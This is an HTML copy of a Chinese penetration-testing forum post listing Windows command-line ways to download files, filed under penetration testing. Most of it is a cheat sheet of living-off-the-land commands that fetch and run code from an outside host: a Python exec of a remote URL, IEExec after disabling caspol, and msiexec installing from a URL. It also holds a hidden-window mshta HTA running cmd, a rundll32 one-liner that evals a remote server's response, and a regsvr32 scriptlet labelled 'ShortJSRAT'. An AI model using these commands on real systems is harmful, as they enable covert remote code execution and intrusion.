@@ -1,0 +1,220 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>Windows下命令行下载文件总结</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>Windows下命令行下载文件总结</h1>
+
+<div class="meta">
+
+作者：godblack
+
+<br>
+
+发布时间：2019-01-12 22:39:46
+
+<br>
+
+浏览：15283
+
+&nbsp;&nbsp;
+
+评论：1
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">Windows下命令行下载文件总结</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2019-01-12 22:39:46</span>
+<span class="meta_comments"><a href="articles-49501.html#comments">1</a></span>
+                        <span class="meta_author"><a href="members-profile-4976.html" title="godblack" rel="author" class="article-meta-data"><i class="fa fa-user"></i>godblack</a></span>
+                        <span class="meta_eyes">15283</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+From：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fpayloads.online%2Farchivers%2F2017-11-08%2F1%230x04-bitsadmin" target="_blank">https://payloads.online/archivers/2017-11-08/1#0x04-bitsadmin</a><br>
+<br>
+0x00 Powershell<br>
+0x01 ftp<br>
+0x02 IPC$<br>
+0x03 Certutil<br>
+0x04 bitsadmin<br>
+0x05 msiexec<br>
+0x06 IEExec<br>
+0x07 python<br>
+0x08 mshta<br>
+0x09 rundll32<br>
+0x10 regsvr32<br>
+结语<br>
+<br>
+<strong>0x00 Powershell</strong><br>
+<br>
+win2003、winXP不支持<div id="code0"><pre><code>$client = new-object System.Net.WebClient<br>
+<br>
+$client.DownloadFile(‘http://payloads.online/file.tar.gz’, ‘E:\file.tar.gz’)</code></pre></div><strong>0x01 ftp</strong><div id="code1"><pre><code>ftp 192.168.3.2<br>
+<br>
+输入用户名和密码后<br>
+<br>
+lcd E:\file # 进入E盘下的file目录<br>
+<br>
+cd www # 进入服务器上的www目录<br>
+<br>
+get access.log # 将服务器上的access.log下载到E:\file</code></pre></div>可以参考：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fbaike.baidu.com%2Fitem%2Fftp%2F13839" target="_blank">https://baike.baidu.com/item/ftp/13839</a><br>
+<br>
+<strong>0x02 IPC$</strong><div id="code2"><pre><code>copy \192.168.3.1\c$\test.exe E:\file</code></pre></div>可以参考：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.163164.com%2Fjiqiao%2F163164com011.htm" target="_blank">http://www.163164.com/jiqiao/163164com011.htm</a><br>
+<br>
+<strong>0x03 Certutil</strong><br>
+<br>
+可以参考：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Ftechnet.microsoft.com%2Fzh-cn%2Flibrary%2Fcc773087" target="_blank">https://technet.microsoft.com/zh-cn/library/cc773087</a>(WS.10).aspx<br>
+<br>
+应用到: Windows Server 2003, Windows Server 2003 R2, Windows Server 2003 with SP1, Windows Server 2003 with SP2<div id="code3"><pre><code>certutil.exe -urlcache -split -f http://192.168.3.1/test.txt file.txt</code></pre></div><strong>0x04 bitsadmin</strong><br>
+<br>
+可以参考：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fmsdn.microsoft.com%2Fen-us%2Flibrary%2Faa362813" target="_blank">https://msdn.microsoft.com/en-us/library/aa362813</a>(v=vs.85).aspx<div id="code4"><pre><code>&nbsp; &nbsp; 1、bitsadmin /rawreturn /transfer getfile http://192.168.3.1/test.txt E:\file\test.txt<br>
+&nbsp; &nbsp; 2、bitsadmin /rawreturn /transfer getpayload http://192.168.3.1/test.txt E:\file\test.txt</code></pre></div><strong>0x05 msiexec</strong><div id="code5"><pre><code>msiexec /q /i http://192.168.3.1/test.txt</code></pre></div><strong>0x06 IEExec</strong><div id="code6"><pre><code>C:\Windows\Microsoft.NET\Framework\v2.0.50727&gt; caspol -s off<br>
+<br>
+C:\Windows\Microsoft.NET\Framework\v2.0.50727&gt; IEExec http://192.168.3.1/test.exe</code></pre></div><strong>0x07 python</strong><div id="code7"><pre><code>C:\python27\python.exe -c “import urllib2; exec urllib2.urlopen(‘http://192.168.3.1/test.zip’).read();”</code></pre></div><strong>0x08 mshta</strong><br>
+<br>
+mshta <a href="https://www.t00ls.com/link.html?url=https%3A%2F%2F192.168.3.1%2Frun.hta" target="_blank">http://192.168.3.1/run.hta</a><br>
+<br>
+run.hta 内容如下：<div id="code8"><pre><code>&lt;HTML&gt; <br>
+&lt;meta http-equiv="Content-Type" content="text/html; charset=utf-8"&gt;<br>
+&lt;HEAD&gt; <br>
+&lt;script language="VBScript"&gt;<br>
+Window.ReSizeTo 0, 0<br>
+Window.moveTo -2000,-2000<br>
+Set objShell = CreateObject("Wscript.Shell")<br>
+objShell.Run "cmd.exe /c net user" // 这里填写命令<br>
+self.close<br>
+&lt;/script&gt;<br>
+&lt;body&gt;<br>
+demo<br>
+&lt;/body&gt;<br>
+&lt;/HEAD&gt; <br>
+&lt;/HTML&gt;</code></pre></div><strong>0x09 rundll32</strong><div id="code9"><pre><code>rundll32.exe javascript:"\..\mshtml,RunHTMLApplication ";document.write();h=new%20ActiveXObject("WinHttp.WinHttpRequest.5.1");h.Open("GET","http://127.0.0.1:8081/connect",false);try{h.Send();b=h.ResponseText;eval(b);}catch(e){new%20ActiveXObject("WScript.Shell").Run("cmd /c taskkill /f /im rundll32.exe",0,true);}%</code></pre></div>其实还是依赖于WScript.shell这个组件<br>
+<br>
+<strong>0x10 regsvr32</strong><br>
+<br>
+regsvr32 /u /s /i:<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2F192.168.3.1%2Ftest.data" target="_blank">http://192.168.3.1/test.data</a> scrobj.dll<br>
+<br>
+test.data内容：<div id="code10"><pre><code>&lt;?XML version="1.0"?&gt;<br>
+&lt;scriptlet&gt;<br>
+&lt;registration<br>
+&nbsp; &nbsp; progid="ShortJSRAT"<br>
+&nbsp; &nbsp; classid="{10001111-0000-0000-0000-0000FEEDACDC}" &gt;<br>
+&nbsp; &nbsp; &lt;!-- Learn from Casey Smith @subTee --&gt;<br>
+&nbsp; &nbsp; &lt;script language="JScript"&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;![CDATA[<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;ps&nbsp;&nbsp;= "cmd.exe /c calc.exe";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;new ActiveXObject("WScript.Shell").Run(ps,0,true);<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;]]&gt;<br>
+&lt;/script&gt;<br>
+&lt;/registration&gt;<br>
+&lt;/scriptlet&gt;</code></pre></div>还可以利用 <a href="https://github.com/CroweCybersecurity/ps1encode" target="_blank">https://github.com/CroweCybersecurity/ps1encode</a> 生成sct(COM scriptlet - requires a webserver to stage the payload)<br>
+<br>
+regsvr32 /u /s /i:<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2F192.168.3.1%2Ftest.sct" target="_blank">http://192.168.3.1/test.sct</a> scrobj.dll<br>
+<br>
+<strong>结语</strong><br>
+<br>
+没有总结太多交互式下载文件的，这类的不太适用我们所遇到的场景，如果还有更多方式，后面再填补进来</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/49/76_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-4976.html"><span class="gif_csc" style="color: #9400D3; text-shadow: 2px 2px 5px #9400D3; font-weight: 800;">godblack</span></a><span class="posts">494篇文章</span><span class="posts">1209篇回复</span><span class="verify"><img src="/images/certification.png" alt="T00ls认证专家。" title="T00ls认证专家。"></span>
+        <p><span class="vcard author"><span class="fn">一个高尚的人，一个纯粹的人，一个有道德的人，一个脱离了低级趣味的人，一个有益于人民的人。</span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
